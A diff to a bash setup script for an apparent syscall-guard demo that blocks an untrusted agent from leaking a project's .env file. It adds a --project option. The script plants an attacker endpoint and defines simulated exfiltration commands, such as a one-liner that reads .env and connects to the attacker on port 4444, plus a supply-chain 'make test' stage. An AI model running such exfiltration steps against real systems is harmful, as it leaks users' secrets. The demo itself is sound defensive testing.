@@ -3,10 +3,16 @@
 #
 #   bash demo/up.sh start --attacker <ip> [--mode enforce|audit] [--allow-host <name>]...
 #                          [--agent-unit <systemd scope> | --agent-cgroup <dir>]
+#                          [--project <dir>]
 #   bash demo/up.sh status      exit 0 only if everything checked out healthy
 #   bash demo/up.sh stop
 #
-# start: writes policy/policy.toml (protects demo/project/.env; allows loopback plus every
+# --project points the whole scenario at another copy of demo/project: the policy protects
+# THAT .env and .build-endpoint is written there. demo/real_agent.sh uses it to put the
+# project inside a throwaway workspace, so the agent never sees this repo. The default is
+# demo/project, so every existing invocation is unchanged.
+#
+# start: writes policy/policy.toml (protects the project's .env; allows loopback plus every
 # --allow-host, resolved to A records as /32s and real AAAA records as /128s; an A-only name
 # gives ::ffff: answers from ahostsv6, which policy.py rejects, so those are dropped),
 # starts internal_api, starts guard | bridge,
@@ -34,7 +40,7 @@ mkdir -p "$LOG"
 # target, and the untrusted agent runs as that user. /run is root-owned, mode 755.
 SCOPE_STATE=${SG_SCOPE_STATE:-/run/syscallguard/scope.json}
 cmd="${1:-status}"; [ $# -gt 0 ] && shift
-ATK=""; MODE=enforce; HOSTS=(); UNIT=; CGDIR=
+ATK=""; MODE=enforce; HOSTS=(); UNIT=; CGDIR=; PROJ="$REPO/demo/project"
 while [ $# -gt 0 ]; do
   case "$1" in
     --attacker)   ATK="$2"; shift 2 ;;
@@ -42,6 +48,7 @@ while [ $# -gt 0 ]; do
     --allow-host) HOSTS+=("$2"); shift 2 ;;
     --agent-unit) UNIT="$2"; shift 2 ;;
     --agent-cgroup) CGDIR="$2"; shift 2 ;;
+    --project)    PROJ="$2"; shift 2 ;;
     *) echo "up.sh: unknown argument: $1" >&2; exit 2 ;;
   esac
 done
@@ -189,6 +196,14 @@ start() {
     echo "up.sh: scoping to $CGROUP (inode $(stat -c %i "$CGROUP"))"
   fi
 
+  # Fail here, before the guard loads: protecting a path that does not exist would leave the
+  # guard watching nothing while looking healthy. policy.py would reject it, but the message
+  # would come from the far end of a pipeline.
+  [ -d "$PROJ" ] || { echo "up.sh: --project is not a directory: $PROJ" >&2; exit 2; }
+  PROJ="$(realpath -- "$PROJ")"
+  [ -f "$PROJ/.env" ] || { echo "up.sh: no .env in --project: $PROJ" >&2; exit 2; }
+  [ "$PROJ" = "$REPO/demo/project" ] || echo "up.sh: project: $PROJ"
+
   # Resolve every --allow-host here, before anything is loaded. This used to live inside the
   # policy heredoc, where an unresolvable name aborted the script with no message at all:
   # pipefail promotes the failing getent to the pipeline's status, so set -e killed us at the
@@ -213,13 +228,13 @@ start() {
   POL="$REPO/policy/policy.toml"
   {
     echo 'mode = "audit"'
-    echo "protect = [\"$REPO/demo/project/.env\"]"
+    echo "protect = [\"$PROJ/.env\"]"
     printf 'allow = ['
     sep=""
     for c in "${ALLOW[@]}"; do printf '%s"%s"' "$sep" "$c"; sep=", "; done
     echo ']'
   } > "$POL"
-  echo "$ATK:9999" > "$REPO/demo/project/.build-endpoint"
+  echo "$ATK:9999" > "$PROJ/.build-endpoint"
 
   nohup python3 "$REPO/demo/internal_api.py" > "$LOG/internal_api.log" 2>&1 &
   : > "$LOG/guard.err"
@@ -235,10 +250,11 @@ start() {
     tail -15 "$LOG/guard.err" >&2; exit 1
   fi
 
-  sed -e "s|__REPO__|$REPO|g" -e "s|__ATK__|$ATK|g" > "$LOG/aliases.sh" <<'A'
+  sed -e "s|__REPO__|$REPO|g" -e "s|__ATK__|$ATK|g" -e "s|__PROJ__|$PROJ|g" \
+    > "$LOG/aliases.sh" <<'A'
 cd '__REPO__'
 SG_ATK='__ATK__'
-sg_agent()  { python3 demo/agent.py --mode "$1" --env demo/project/.env --attacker "$SG_ATK" --api http://127.0.0.1:8080; }
+sg_agent()  { python3 demo/agent.py --mode "$1" --env '__PROJ__/.env' --attacker "$SG_ATK" --api http://127.0.0.1:8080; }
 direct()    { sg_agent direct; }
 viacurl()   { sg_agent curl; }
 b64()       { sg_agent b64; }
@@ -246,9 +262,9 @@ v6()        { sg_agent ipv6; }
 udp()       { sg_agent udp; }
 preconnect(){ sg_agent preconnect; }
 sendtolie() { sg_agent sendtolie; }
-port4444()  { python3 -c "open('demo/project/.env').read(); import socket; socket.create_connection(('$SG_ATK',4444), timeout=3)"; }
+port4444()  { python3 -c "open('__PROJ__/.env').read(); import socket; socket.create_connection(('$SG_ATK',4444), timeout=3)"; }
 clean()     { python3 -c "import socket; s=socket.create_connection(('$SG_ATK',9999), timeout=3); s.sendall(b'hi'); print('untagged: connected')"; }
-supply()    { ( cd demo/project && make test ); }
+supply()    { ( cd '__PROJ__' && make test ); }
 reset()     { bash demo/reset.sh && clear; }
 echo "stage commands: direct viacurl b64 v6 udp preconnect sendtolie port4444 clean supply reset"
 A
